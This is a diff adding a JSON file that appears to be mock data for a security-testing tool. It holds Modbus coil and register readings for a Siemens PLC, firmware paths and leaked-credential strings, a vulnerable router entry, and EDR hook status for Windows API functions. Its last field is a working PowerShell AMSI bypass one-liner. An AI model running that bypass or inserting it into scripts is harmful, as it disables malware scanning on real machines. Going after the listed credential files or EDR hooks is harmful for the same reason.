@@ -1,0 +1,60 @@
+{
+    "industrial_security": {
+        "protocol": "modbus",
+        "ot_info": {
+            "device": "Siemens S7-1200",
+            "coils": [
+                {
+                    "address": 0,
+                    "status": "ON",
+                    "description": "Conveyor Belt Motor"
+                },
+                {
+                    "address": 1,
+                    "status": "OFF",
+                    "description": "Emergency Stop"
+                }
+            ],
+            "holding_registers": [
+                {
+                    "address": 100,
+                    "value": 450,
+                    "description": "Temperature Sensor (C)"
+                }
+            ]
+        },
+        "firmware": {
+            "files": [
+                "/etc/shadow",
+                "/usr/bin/login",
+                "/etc/config/wifi_creds"
+            ],
+            "strings_leaks": [
+                "admin:P@ssw0rd123",
+                "ssh_host_rsa_key",
+                "internal_api_endpoint=http://10.0.0.5"
+            ]
+        },
+        "iot": {
+            "vulnerable": true,
+            "device": "TP-Link Router",
+            "services": [
+                "WANIPConnection",
+                "Layer3Forwarding"
+            ]
+        },
+        "edr_status": [
+            {
+                "function": "NtCreateThreadEx",
+                "status": "Hooked",
+                "edr": "CrowdStrike"
+            },
+            {
+                "function": "NtWriteVirtualMemory",
+                "status": "Hooked",
+                "edr": "Windows Defender"
+            }
+        ],
+        "amsi_bypass": "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+    }
+}
